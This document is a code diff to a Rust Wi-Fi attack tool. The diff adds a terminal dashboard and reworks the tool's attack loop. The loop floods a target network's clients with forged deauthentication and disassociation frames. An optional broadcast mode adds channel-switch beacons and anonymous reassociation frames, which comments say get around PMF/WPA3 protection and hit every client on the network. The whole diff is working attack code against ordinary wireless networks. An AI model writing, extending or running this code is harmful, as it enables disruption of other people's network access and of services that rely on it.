@@ -3,6 +3,7 @@ mod cli;
 mod dot11;
 mod frames;
 mod net;
+mod ui;
 mod util;
 
 use std::collections::HashMap;
@@ -10,6 +11,8 @@ use std::os::unix::io::RawFd;
 use std::process::{exit, Command};
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::time::{Duration, Instant};
+
+use ratatui::DefaultTerminal;
 
 use cli::Config;
 use util::{bad, bold, fmt_mac, good, info, kick, warn, Mac, BROADCAST};
@@ -29,6 +32,11 @@ struct Target {
     rsn_ie: Vec<u8>,
 }
 
+struct ClientStat {
+    bursts: u64,
+    last_seen: Instant,
+}
+
 fn main() {
     let cfg = cli::parse();
 
@@ -37,7 +45,10 @@ fn main() {
         exit(1);
     }
 
-    print_banner();
+    let tui_mode = !cfg.no_tui && unsafe { libc::isatty(1) } == 1;
+    if !tui_mode {
+        print_banner();
+    }
 
     let mut monitor_set = false;
     if cfg.auto_monitor {
@@ -77,22 +88,42 @@ fn main() {
         whitelist.insert(mac);
     }
 
-    info(&format!("Interface  : {}", cfg.interface));
-    info(&format!("Target SSID: {}", bold(&cfg.ssid)));
+    if !tui_mode {
+        info(&format!("Interface  : {}", cfg.interface));
+        info(&format!("Target SSID: {}", bold(&cfg.ssid)));
+    }
 
-    let mut target = match discover(fd, &cfg) {
+    // Bring up the dashboard (and its boot animation) before discovery so the
+    // scan renders inside it. Logs are buffered for the log pane from here on.
+    let mut term_opt: Option<DefaultTerminal> = None;
+    if tui_mode {
+        util::set_color(false);
+        util::set_tui(true);
+        let mut term = ratatui::init();
+        let _ = ui::intro(&mut term, &cfg.ssid);
+        term_opt = Some(term);
+    }
+
+    let mut target = match discover(fd, &cfg, term_opt.as_mut()) {
         Some(t) => t,
         None => {
-            match cfg.bssid {
-                Some(b) => bad(&format!(
-                    "BSSID {} for SSID '{}' not found.",
-                    fmt_mac(&b),
-                    cfg.ssid
-                )),
-                None => bad(&format!("SSID '{}' not found.", cfg.ssid)),
+            if term_opt.is_some() {
+                ratatui::restore();
+                util::set_tui(false);
+                util::set_color(true);
+            }
+            if !STOP.load(Ordering::SeqCst) {
+                match cfg.bssid {
+                    Some(b) => bad(&format!(
+                        "BSSID {} for SSID '{}' not found.",
+                        fmt_mac(&b),
+                        cfg.ssid
+                    )),
+                    None => bad(&format!("SSID '{}' not found.", cfg.ssid)),
+                }
             }
             cleanup(fd, &cfg, monitor_set);
-            exit(1);
+            exit(if STOP.load(Ordering::SeqCst) { 0 } else { 1 });
         }
     };
 
@@ -104,18 +135,36 @@ fn main() {
         libc::signal(libc::SIGINT, on_sigint as *const () as libc::sighandler_t);
     }
 
-    run(fd, &cfg, &mut target, &whitelist);
+    let clients = run(fd, &cfg, &mut target, &whitelist, term_opt.as_mut());
 
+    if term_opt.is_some() {
+        ratatui::restore();
+        util::set_tui(false);
+        util::set_color(true);
+    }
+    summary(&clients);
     cleanup(fd, &cfg, monitor_set);
 }
 
-fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collections::HashSet<Mac>) {
+fn run(
+    fd: RawFd,
+    cfg: &Config,
+    target: &mut Target,
+    whitelist: &std::collections::HashSet<Mac>,
+    mut tui: Option<&mut DefaultTerminal>,
+) -> HashMap<Mac, ClientStat> {
     let ap = target.bssid;
-    let mut clients: HashMap<Mac, u64> = HashMap::new();
+    let mut clients: HashMap<Mac, ClientStat> = HashMap::new();
     // Forced targets: attacked every round whether or not we ever see them
     // transmit (covers an idle client that never shows up in a data frame).
     for c in &cfg.clients {
-        clients.insert(*c, 0);
+        clients.insert(
+            *c,
+            ClientStat {
+                bursts: 0,
+                last_seen: Instant::now(),
+            },
+        );
         info(&format!("Forced target: {}", bold(&fmt_mac(c))));
     }
     let mut seq: u16 = 0;
@@ -128,10 +177,18 @@ fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collection
         .unwrap_or_else(Instant::now);
     let mut buf = [0u8; 4096];
 
+    // Animation / TX-rate bookkeeping for the dashboard.
+    let start = Instant::now();
+    let mut tick = 0usize;
+    let mut last_render = start.checked_sub(Duration::from_secs(1)).unwrap_or(start);
+    let mut last_rate = start;
+    let mut prev_frames = 0u64;
+    let mut rate: Vec<u64> = vec![0; 48];
+
     if cfg.scan_only {
         info("Scan-only mode: discovering clients, sending nothing.");
     } else {
-        info("Running. Ctrl+C to stop.");
+        info("Running. Press q or Ctrl-C to stop.");
     }
 
     while !STOP.load(Ordering::SeqCst) {
@@ -150,9 +207,17 @@ fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collection
                         }
                     } else if let Some(c) = dot11::data_client(frame, &ap) {
                         if c != ap && !whitelist.contains(&c) {
-                            if let std::collections::hash_map::Entry::Vacant(e) = clients.entry(c) {
-                                e.insert(0);
-                                info(&format!("New client  : {}", bold(&fmt_mac(&c))));
+                            match clients.entry(c) {
+                                std::collections::hash_map::Entry::Occupied(mut e) => {
+                                    e.get_mut().last_seen = Instant::now();
+                                }
+                                std::collections::hash_map::Entry::Vacant(e) => {
+                                    e.insert(ClientStat {
+                                        bursts: 0,
+                                        last_seen: Instant::now(),
+                                    });
+                                    info(&format!("New client  : {}", bold(&fmt_mac(&c))));
+                                }
                             }
                         }
                     }
@@ -165,64 +230,103 @@ fn run(fd: RawFd, cfg: &Config, target: &mut Target, whitelist: &std::collection
             round += 1;
             attack_round(fd, cfg, target, &mut clients, &mut seq, round, log_every);
             last = Instant::now();
+        }
+
+        if tui.is_some() {
+            if ui::quit_requested() {
+                STOP.store(true, Ordering::SeqCst);
+            }
+            if last_rate.elapsed() >= Duration::from_millis(1000) {
+                let f = net::frames_sent();
+                rate.push(f.saturating_sub(prev_frames));
+                if rate.len() > 60 {
+                    rate.remove(0);
+                }
+                prev_frames = f;
+                last_rate = Instant::now();
+            }
+            if last_render.elapsed() >= Duration::from_millis(66) {
+                tick += 1;
+                last_render = Instant::now();
+                let now = Instant::now();
+                let mut cl: Vec<(Mac, u64, u64)> = clients
+                    .iter()
+                    .map(|(m, s)| (*m, s.bursts, now.duration_since(s.last_seen).as_secs()))
+                    .collect();
+                cl.sort_by(|a, b| b.1.cmp(&a.1));
+                cl.truncate(128);
+                let vectors = vectors_label(cfg);
+                let dash = ui::Dash {
+                    version: env!("CARGO_PKG_VERSION"),
+                    ssid: &target.ssid,
+                    bssid: fmt_mac(&ap),
+                    channel: target.channel,
+                    band: band(target.channel),
+                    security: sec_label(target.pmf, target.wpa3),
+                    vectors: &vectors,
+                    scan_only: cfg.scan_only,
+                    frames: net::frames_sent(),
+                    rate: &rate,
+                    clients: &cl,
+                    elapsed: start.elapsed().as_secs(),
+                    tick,
+                };
+                if let Some(term) = tui.as_deref_mut() {
+                    let _ = ui::dashboard(term, &dash);
+                }
+            }
+            std::thread::sleep(Duration::from_millis(5));
         } else {
             std::thread::sleep(Duration::from_millis(3));
         }
     }
 
-    println!();
-    summary(&clients);
+    clients
+}
+
+fn vectors_label(cfg: &Config) -> String {
+    let broadcast = cfg.broadcast || cfg.all_vectors;
+    let mut v: Vec<&str> = Vec::new();
+    if !cfg.disable_deauth {
+        v.push("DEAUTH+DISASSOC");
+    }
+    if broadcast {
+        if !cfg.disable_csa {
+            v.push("CSA-BEACON");
+        }
+        if !cfg.disable_anon {
+            v.push("ANON-REASSOC");
+        }
+    }
+    if v.is_empty() {
+        return "none".to_string();
+    }
+    let scope = if broadcast {
+        " (broadcast)"
+    } else {
+        " (targeted)"
+    };
+    format!("{}{}", v.join("+"), scope)
 }
 
 fn attack_round(
     fd: RawFd,
     cfg: &Config,
     target: &Target,
-    clients: &mut HashMap<Mac, u64>,
+    clients: &mut HashMap<Mac, ClientStat>,
     seq: &mut u16,
     round: u64,
     log_every: u64,
 ) {
     let ap = target.bssid;
-    let protected = target.pmf || target.wpa3;
-    let pmf_vectors = protected || cfg.all_vectors;
-    let classic_vectors = !protected || cfg.all_vectors;
+    let broadcast = cfg.broadcast || cfg.all_vectors;
 
-    if pmf_vectors {
-        if !cfg.disable_csa {
-            for count in (0..6u8).rev() {
-                *seq = seq.wrapping_add(1);
-                let f = frames::csa_beacon(
-                    &ap,
-                    &target.ssid,
-                    target.channel,
-                    &target.rsn_ie,
-                    cfg.csa_channel,
-                    count,
-                    *seq,
-                    1,
-                );
-                net::send(fd, &f);
-            }
-            net::send(fd, &frames::csa_action(&ap, cfg.csa_channel, 3, 1));
-        }
-        if !cfg.disable_anon {
-            for _ in 0..cfg.count.min(4) {
-                *seq = seq.wrapping_add(1);
-                net::send(fd, &frames::anon_reassociation(&ap, &target.ssid, *seq));
-            }
-        }
-        if round.is_multiple_of(log_every) {
-            kick(&format!(
-                "PMF-resistant sweep: CSA -> ch {}, anonymous reassoc on {}",
-                cfg.csa_channel,
-                bold(&fmt_mac(&ap))
-            ));
-        }
-    }
-
-    if classic_vectors && !cfg.disable_deauth {
-        let macs: Vec<Mac> = clients.keys().copied().collect();
+    // Whitelist-safe baseline: unicast deauth + disassoc per non-whitelisted
+    // client (whitelisted MACs are never inserted, so this list is safe to hit).
+    // This drops any client that hasn't negotiated PMF; PMF clients ignore it,
+    // which is what PMF is for. Nothing here forges a protected frame.
+    let macs: Vec<Mac> = clients.keys().copied().collect();
+    if !cfg.disable_deauth {
         for c in &macs {
             for _ in 0..cfg.count {
                 *seq = seq.wrapping_add(1);
@@ -240,13 +344,52 @@ fn attack_round(
                     &frames::disassoc_from_client(&ap, c, *seq, frames::REASON_LEAVING_BSS),
                 );
             }
-            let n = clients.get_mut(c).unwrap();
-            *n += 1;
+            let stat = clients.get_mut(c).unwrap();
+            stat.bursts += 1;
             if round.is_multiple_of(log_every) {
-                kick(&format!("Kicked {}  (bursts: {})", bold(&fmt_mac(c)), n));
+                kick(&format!(
+                    "Kicked {}  (bursts: {})",
+                    bold(&fmt_mac(c)),
+                    stat.bursts
+                ));
             }
         }
-        if cfg.broadcast || macs.is_empty() {
+    }
+
+    // Broadcast / AP-wide vectors. The CSA beacon is unprotected and anon-reassoc
+    // makes the AP itself do the kick, so these are the only frames that reach a
+    // PMF/WPA3 client, but they hit the whole BSS and cannot honor a whitelist,
+    // so they are opt-in via --broadcast.
+    if broadcast {
+        if !cfg.disable_csa {
+            for count in (0..6u8).rev() {
+                *seq = seq.wrapping_add(1);
+                net::send(
+                    fd,
+                    &frames::csa_beacon(
+                        &ap,
+                        &target.ssid,
+                        target.channel,
+                        &target.rsn_ie,
+                        cfg.csa_channel,
+                        count,
+                        *seq,
+                        1,
+                    ),
+                );
+            }
+            net::send(
+                fd,
+                &frames::csa_action(&BROADCAST, &ap, cfg.csa_channel, 3, 1),
+            );
+        }
+        if !cfg.disable_anon {
+            for _ in 0..cfg.count.min(4) {
+                *seq = seq.wrapping_add(1);
+                net::send(fd, &frames::anon_reassociation(&ap, &target.ssid, *seq));
+            }
+        }
+        if !cfg.disable_deauth {
             for _ in 0..cfg.count {
                 *seq = seq.wrapping_add(1);
                 net::send(
@@ -255,10 +398,16 @@ fn attack_round(
                 );
             }
         }
+        if round.is_multiple_of(log_every) {
+            kick(&format!(
+                "Broadcast sweep on {} (CSA beacon + reassoc, whole BSS)",
+                bold(&fmt_mac(&ap))
+            ));
+        }
     }
 }
 
-fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
+fn discover(fd: RawFd, cfg: &Config, mut tui: Option<&mut DefaultTerminal>) -> Option<Target> {
     let channels: Vec<u8> = match cfg.channel {
         Some(c) => vec![c],
         None => default_channels(),
@@ -268,17 +417,20 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
     } else {
         Duration::from_millis(300)
     };
-    info(&format!(
-        "Scanning for '{}' across {} channel(s)...",
-        cfg.ssid,
-        channels.len()
-    ));
+    if tui.is_none() {
+        info(&format!(
+            "Scanning for '{}' across {} channel(s)...",
+            cfg.ssid,
+            channels.len()
+        ));
+    }
 
     // Collect every BSSID that advertises the SSID, keyed by BSSID, so a
     // band-steered or mesh network doesn't get reduced to whichever radio we
     // happened to hear first. Two passes to catch slow or 5 GHz beacons.
     let mut found: HashMap<Mac, Target> = HashMap::new();
     let mut buf = [0u8; 4096];
+    let mut tick = 0usize;
 
     for _sweep in 0..2 {
         for &ch in &channels {
@@ -286,6 +438,14 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
                 return None;
             }
             set_channel(&cfg.interface, ch);
+            if let Some(term) = tui.as_deref_mut() {
+                tick += 1;
+                let _ = ui::scanning(term, &cfg.ssid, ch, found.len(), tick);
+                if ui::quit_requested() {
+                    STOP.store(true, Ordering::SeqCst);
+                    return None;
+                }
+            }
             let t0 = Instant::now();
             while t0.elapsed() < dwell {
                 match net::recv(fd, &mut buf) {
@@ -307,6 +467,10 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
                             if cfg.bssid == Some(t.bssid) {
                                 return Some(t);
                             }
+                            // --first: take the first match, no picker, no full sweep.
+                            if cfg.first && cfg.bssid.is_none() {
+                                return Some(t);
+                            }
                             found.insert(t.bssid, t);
                         }
                     }
@@ -316,11 +480,15 @@ fn discover(fd: RawFd, cfg: &Config) -> Option<Target> {
         }
     }
 
-    select_target(found, cfg)
+    select_target(found, cfg, tui)
 }
 
 /// Pick one AP out of everything discovered for the SSID.
-fn select_target(found: HashMap<Mac, Target>, cfg: &Config) -> Option<Target> {
+fn select_target(
+    found: HashMap<Mac, Target>,
+    cfg: &Config,
+    tui: Option<&mut DefaultTerminal>,
+) -> Option<Target> {
     // If a specific BSSID was requested we only reach here when it was unseen.
     if cfg.bssid.is_some() {
         return None;
@@ -335,29 +503,45 @@ fn select_target(found: HashMap<Mac, Target>, cfg: &Config) -> Option<Target> {
     }
 
     aps.sort_by_key(|t| t.channel);
-    warn(&format!(
-        "{} APs advertise '{}' (band-steering or mesh):",
-        aps.len(),
-        cfg.ssid
-    ));
-    for (i, t) in aps.iter().enumerate() {
-        println!(
-            "    [{}] {}  ch {:<3} {:<7} [{}]",
-            i + 1,
-            fmt_mac(&t.bssid),
-            t.channel,
-            band(t.channel),
-            sec_label(t.pmf, t.wpa3)
-        );
-    }
+    let labels: Vec<String> = aps
+        .iter()
+        .map(|t| {
+            format!(
+                "{}   ch {:<3} {:<7} [{}]",
+                fmt_mac(&t.bssid),
+                t.channel,
+                band(t.channel),
+                sec_label(t.pmf, t.wpa3)
+            )
+        })
+        .collect();
 
-    let idx = if unsafe { libc::isatty(0) } == 1 {
-        prompt_index(aps.len())
-    } else {
-        warn("Non-interactive: using [1]. Pass --bssid to target a specific AP.");
-        0
-    };
-    Some(aps.swap_remove(idx))
+    match tui {
+        Some(term) => match ui::pick_ap(term, &cfg.ssid, &labels) {
+            Some(idx) => Some(aps.swap_remove(idx)),
+            None => {
+                STOP.store(true, Ordering::SeqCst);
+                None
+            }
+        },
+        None => {
+            warn(&format!(
+                "{} APs advertise '{}' (band-steering or mesh):",
+                aps.len(),
+                cfg.ssid
+            ));
+            for (i, l) in labels.iter().enumerate() {
+                println!("    [{}] {}", i + 1, l);
+            }
+            let idx = if unsafe { libc::isatty(0) } == 1 {
+                prompt_index(aps.len())
+            } else {
+                warn("Non-interactive: using [1]. Pass --bssid to target a specific AP.");
+                0
+            };
+            Some(aps.swap_remove(idx))
+        }
+    }
 }
 
 fn prompt_index(n: usize) -> usize {
@@ -411,27 +595,29 @@ fn announce_target(t: &Target, cfg: &Config) {
     if cfg.scan_only {
         return;
     }
-    if t.pmf || t.wpa3 || cfg.all_vectors {
+    let broadcast = cfg.broadcast || cfg.all_vectors;
+    if broadcast {
         info(&format!(
-            "PMF/WPA3 path: CSA beacons -> ch {}, CSA action, anonymous reassociation (no password needed)",
+            "Broadcast mode: unicast deauth + broadcast CSA (ch {}) + reassoc.",
             cfg.csa_channel
         ));
-        if t.wpa3 {
-            warn("WPA3+PMF is designed to resist forged frames; these vectors are best-effort, not guaranteed.");
-        }
+        warn("--broadcast hits the whole BSS; the whitelist is NOT honored.");
     } else {
-        info("Open-management path: deauthentication + disassociation (both directions)");
+        info("Whitelist-safe: unicast deauth + disassoc to non-whitelisted clients only.");
+        if t.pmf || t.wpa3 {
+            warn("PMF/WPA3 detected: those clients ignore forged per-client frames. Add --broadcast to disconnect them (broadcast CSA + reassoc, whole BSS, no whitelist).");
+        }
     }
 }
 
-fn summary(clients: &HashMap<Mac, u64>) {
+fn summary(clients: &HashMap<Mac, ClientStat>) {
     if clients.is_empty() {
         info("No clients were kicked this session.");
         return;
     }
     info("Session summary:");
-    let mut rows: Vec<(&Mac, &u64)> = clients.iter().collect();
-    rows.sort_by(|a, b| b.1.cmp(a.1));
+    let mut rows: Vec<(&Mac, u64)> = clients.iter().map(|(m, s)| (m, s.bursts)).collect();
+    rows.sort_by(|a, b| b.1.cmp(&a.1));
     for (mac, bursts) in rows {
         println!("    {:<20} {} bursts", fmt_mac(mac), bursts);
     }
